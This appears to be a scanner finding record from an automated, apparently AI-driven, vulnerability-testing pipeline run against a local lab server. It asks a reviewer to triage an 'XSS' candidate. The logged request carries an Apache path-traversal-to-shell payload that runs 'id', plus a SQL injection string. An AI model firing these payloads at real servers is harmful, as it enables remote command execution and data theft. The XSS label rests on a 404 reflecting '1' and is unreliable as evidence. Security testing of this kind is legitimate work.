@@ -1,0 +1,96 @@
+{
+  "candidate_id": "cand-0005-http-127-0-0-1-57752-cgi-bin-252e-252e-252e-252e",
+  "vuln_class": "XSS",
+  "target": "http://127.0.0.1:57752",
+  "surface": "http://127.0.0.1:57752/cgi-bin/%252e%252e/%252e%252e/%252e%252e/%252e%252e/bin/sh?q=echo+Content-Type%3A+text%2Fplain%3B+echo%3B+echo+SAGE_CVE41773%3B+id&q=%27+OR+%271%27%3D%271&id=1%27",
+  "parameter": "q",
+  "summary": "XSS candidate from http_request: 1",
+  "score": 0.795,
+  "evidence_ids": [
+    "evi-20261019131327-558a29"
+  ],
+  "missing": [],
+  "state": "discovered",
+  "source": "evidence",
+  "support_count": 1,
+  "source_tools": [
+    "http_request"
+  ],
+  "signal_types": [
+    "reflection"
+  ],
+  "deterministic_evidence_score": 0.35,
+  "evidence_slices": [
+    {
+      "evidence_id": "evi-20261019131327-558a29",
+      "tool": "http_request",
+      "target": "http://127.0.0.1:57752/cgi-bin/%252e%252e/%252e%252e/%252e%252e/%252e%252e/bin/sh?q=echo+Content-Type%3A+text%2Fplain%3B+echo%3B+echo+SAGE_CVE41773%3B+id&q=%27+OR+%271%27%3D%271&id=1%27",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:57752/cgi-bin/%252e%252e/%252e%252e/%252e%252e/%252e%252e/bin/sh?q=echo+Content-Type%3A+text%2Fplain%3B+echo%3B+echo+SAGE_CVE41773%3B+id&q=%27+OR+%271%27%3D%271&id=1%27",
+        "path": null,
+        "params": {
+          "q": "SAGE_REFLECT_7x7",
+          "id": "1"
+        },
+        "parameter": null,
+        "location": null,
+        "baseline_value": null,
+        "template_id": null,
+        "data_keys": [],
+        "json_keys": []
+      },
+      "exit_code": 0,
+      "observations": [
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:57752/cgi-bin/%252e%252e/%252e%252e/%252e%252e/%252e%252e/bin/sh?q=echo+Content-Type%3A+text%2Fplain%3B+echo%3B+echo+SAGE_CVE41773%3B+id&q=%27+OR+%271%27%3D%271&id=1%27&q=SAGE_REFLECT_7x7&id=1",
+          "confidence": 0.95
+        },
+        {
+          "type": "http_status",
+          "value": "404",
+          "confidence": 0.95
+        },
+        {
+          "type": "service",
+          "value": "text/html; charset=iso-8859-1",
+          "confidence": 0.7
+        },
+        {
+          "type": "service",
+          "value": "server:BaseHTTP/0.6 Python/3.11.15, Apache/2.4.50 (Unix)",
+          "confidence": 0.72
+        },
+        {
+          "type": "parameter",
+          "value": "q",
+          "confidence": 0.8
+        },
+        {
+          "type": "parameter",
+          "value": "id",
+          "confidence": 0.8
+        },
+        {
+          "type": "service",
+          "value": "title:404 Not Found",
+          "confidence": 0.7
+        },
+        {
+          "type": "reflection",
+          "value": "1",
+          "confidence": 0.85
+        }
+      ],
+      "stdout_excerpt": "URL: http://127.0.0.1:57752/cgi-bin/%252e%252e/%252e%252e/%252e%252e/%252e%252e/bin/sh?q=echo+Content-Type%3A+text%2Fplain%3B+echo%3B+echo+SAGE_CVE41773%3B+id&q=%27+OR+%271%27%3D%271&id=1%27&q=SAGE_REFLECT_7x7&id=1 Status: 404 Title: 404 Not Found Body: <!DOCTYPE HTML PUBLIC \"-//IETF//DTD HTML 2.0//EN\"> <html><head> <title>404 Not Found</title> </head><body> <h1>Not Found</h1> <p>The requested URL was not found on this server.</p> </body></html>",
+      "stderr_excerpt": "",
+      "deterministic_score": 0.35,
+      "score_reasons": [
+        "step succeeded",
+        "marker reflected"
+      ]
+    }
+  ],
+  "baron_task": "Judge whether this candidate is a real issue, a false positive, or needs a specific next probe."
+}
